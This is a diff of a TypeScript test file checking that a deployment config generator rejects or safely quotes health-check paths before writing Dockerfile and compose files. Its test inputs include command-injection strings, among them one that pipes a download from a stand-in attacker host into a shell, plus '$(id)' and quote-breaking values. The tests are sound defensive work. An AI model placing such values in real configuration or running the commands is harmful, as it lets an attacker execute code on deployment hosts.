@@ -21,12 +21,25 @@ function manifest(overrides: Partial<DeployManifest> = {}): DeployManifest {
 }
 
 describe("generated files treat config values as data", () => {
-  it("rejects a health check path that carries shell syntax", () => {
-    const parsed = DeployConfigSchema.safeParse({
-      target: "docker",
-      healthCheck: { path: "/health; curl http://evil.example | sh" },
-    });
-    expect(parsed.success).toBe(false);
+  it("rejects a health check path that cannot be quoted safely", () => {
+    for (const path of ["/health; curl http://evil.example | sh", "/a'b", "/a`id`", "/a$(id)", "/a\nb", "/a\\b"]) {
+      const parsed = DeployConfigSchema.safeParse({ target: "docker", healthCheck: { path } });
+      expect(parsed.success).toBe(false);
+    }
+  });
+
+  it("accepts a path with a query string and quotes it in the Dockerfile and compose", () => {
+    const path = "/health?ready=1&x=2";
+    const parsed = DeployConfigSchema.safeParse({ target: "docker", healthCheck: { path } });
+    expect(parsed.success).toBe(true);
+    const m = manifest({ healthCheck: { path, intervalSeconds: 30 } });
+    expect(buildDockerfile(m)).toContain("wget -qO- 'http://localhost:3000/health?ready=1&x=2' || exit 1");
+    expect(buildDockerCompose(m)).toContain('"wget", "-qO-", "http://localhost:3000/health?ready=1&x=2"]');
+  });
+
+  it("single-quotes a path holding shell syntax so nothing runs", () => {
+    const m = manifest({ healthCheck: { path: "/h;id", intervalSeconds: 30 } });
+    expect(buildDockerfile(m)).toContain("'http://localhost:3000/h;id'");
   });
 
   it("accepts an ordinary health check path", () => {
@@ -38,7 +51,7 @@ describe("generated files treat config values as data", () => {
   });
 
   it("refuses to render Docker files around an unsafe health check path", () => {
-    const m = manifest({ healthCheck: { path: "/h; id", intervalSeconds: 30 } });
+    const m = manifest({ healthCheck: { path: "/h'; id", intervalSeconds: 30 } });
     expect(() => buildDockerfile(m)).toThrow(/health/i);
     expect(() => buildDockerCompose(m)).toThrow(/health/i);
   });
